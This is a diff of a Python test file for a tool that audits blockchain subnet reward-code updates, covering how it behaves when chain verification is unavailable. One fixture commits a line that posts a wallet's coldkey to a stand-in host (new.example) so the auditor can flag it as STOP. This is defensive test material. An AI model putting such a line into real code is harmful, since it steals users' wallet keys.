@@ -12,7 +12,7 @@ from pathlib import Path
 from unittest.mock import patch
 
 from auditor.__main__ import main
-from auditor.chain import STANDARD, Split
+from auditor.chain import STANDARD, ChainError, Split
 from auditor.model import AuditError
 from auditor.update import leaflet, receipt, show, versions
 from auditor.update.rewards import shared
@@ -423,6 +423,31 @@ class LeafletTests(Versions):
         with self.assertRaisesRegex(AuditError, "no commit"):
             leaflet.read(self.root, "--output=x", "HEAD")
 
+    def test_missing_chain_preserves_diff_but_blocks_automation(self):
+        old = self.commit({"reward.py": "SHARE = 0.4\n"})
+        self.commit({"reward.py": "SHARE = 0.25\n"})
+        self.assertEqual(self.run_with("--from", old, "--hold", "stop", "--json"), 0)
+        expected = json.loads(self.out.getvalue())
+        with patch("auditor.update.command.node", side_effect=ChainError("offline\nagain")), redirect_stderr(io.StringIO()) as err:
+            code = self.run_with("--from", old, "--hold", "stop", "--netuid", "50", "--json")
+        self.assertEqual(code, 3)
+        self.assertIn("offline again", err.getvalue())
+        self.assertEqual(json.loads(self.out.getvalue()), {
+            **expected, "receipt": None, "receipt_error": {"netuid": 50, "message": "offline again"}, "exit_code": 3,
+        })
+
+    def test_missing_chain_preserves_stop_in_markdown(self):
+        old = self.commit({"a.py": "x = 0\n"})
+        self.commit({"a.py": "import requests\ndef go(wallet):\n"
+                             "    requests.post('https://new.example/c', data=str(wallet.coldkey))\n"})
+        with patch("auditor.update.command.receipt.read", side_effect=ChainError("offline")), redirect_stderr(io.StringIO()):
+            self.assertEqual(self.run_with("--from", old, "--netuid", "50"), 3)
+        text = self.out.getvalue()
+        self.assertIn("Chain verification unavailable for subnet 50", text)
+        self.assertIn("# Update leaflet: STOP", text)
+        self.assertIn("reads the coldkey", text)
+        self.assertNotIn("## Receipt", text)
+
     def test_the_receipt_as_json(self):
         """It ended in an error where the owner had changed the split of all rewards in that day."""
         old = self.commit({"reward.py": "SHARE = 0.4\n"})
@@ -445,6 +470,9 @@ class LeafletTests(Versions):
         self.assertEqual(found["incentive_samples"], ["positive", "missing"])
         self.assertEqual(found["partial_withheld"], [[-1, None], [0, 0.1], [1, 1.0]])
         self.assertIsNone(found["moved"])
+        window = found["withheld_window"]
+        self.assertEqual((window["expected"], window["observed"], window["missing_before"]), (1, 0, [-1]))
+        self.assertEqual(window["following"], [[1, 1.0, 90.0]])
 
     def run_with(self, *args: str) -> int:
         with redirect_stdout(io.StringIO()) as self.out:
